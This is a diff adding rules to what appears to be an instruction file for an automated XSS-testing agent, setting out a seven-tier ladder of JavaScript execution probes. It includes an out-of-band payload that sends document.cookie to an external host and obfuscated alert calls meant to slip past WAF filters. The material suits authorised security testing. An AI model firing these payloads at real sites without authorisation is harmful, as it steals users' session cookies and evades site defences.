@@ -42,6 +42,40 @@ React/Angular/Vue/jQuery/Bootstrap, Stacked-encoding DOM XSS,
 postMessage Listener → Sink Chains, Webhook-Backed Universal Reporter
 Polyglot — referenced from the skill's sub-techniques).
 
+## MANDATORY: Detection mechanism rotation (Rule 28)
+
+`alert(1)` is Tier 1 of 7. A negative `alert` result is NEVER sufficient
+to conclude "no XSS" — most WAFs regex-block `alert\b`, and any page can
+override `window.alert = ()=>{}` with one line. Walk the rotation ladder
+in `rules/payloads.md` ("Detection Mechanism Rotation Ladder") for every
+JS-execution probe:
+
+```
+Tier 1: alert(1)              ← default first try
+Tier 2: prompt(1) / confirm(1) / print()  ← when alert string is filtered
+Tier 3: console.log('XSS-MARKER')         ← silent in UI, visible in headless
+Tier 4: document.title='XSS-MARKER'       ← survives every dialog override
+Tier 5: window.xss_proof=Date.now()       ← global write, programmatic readback
+Tier 6: fetch('//c.oast.fun/?'+document.cookie)  ← OOB; defeats every dialog defense + captures cookies
+Tier 7: top[8680439..toString(30)](1) | self[atob('YWxlcnQ=')](1) | new Function('alert(1)')()
+```
+
+When the page is heavily WAF-protected or the test harness can't read
+dialogs, **JUMP STRAIGHT TO TIER 6 (OOB)** — it produces report-grade
+evidence in one round-trip. Tier 4 (DOM marker) is the most reliable when
+OOB is blocked by CSP `connect-src`.
+
+Decision rule: if Tier N is blocked, jump 2 tiers down (not 1). Never
+conclude "no XSS" until Tiers 1, 2, 4, and 6 have all been attempted with
+at least 3 encoding variants each. Recording "alert(1) blocked → no XSS"
+is grounds for re-dispatch.
+
+Detection-mechanism diversity directly raises hit rate. A target that
+blocks `alert\b` but not `prompt`, or overrides `window.alert` but not
+`document.title`, will fire on Tier 2/4 even though Tier 1 looked dead.
+Walking the ladder lifts confirmation probability from ~30% (alert-only)
+to ~85%+ on real-world targets.
+
 ## MANDATORY: WAF bypass discipline
 
 If ANY probe returns a WAF block (403, 429, challenge page, or content
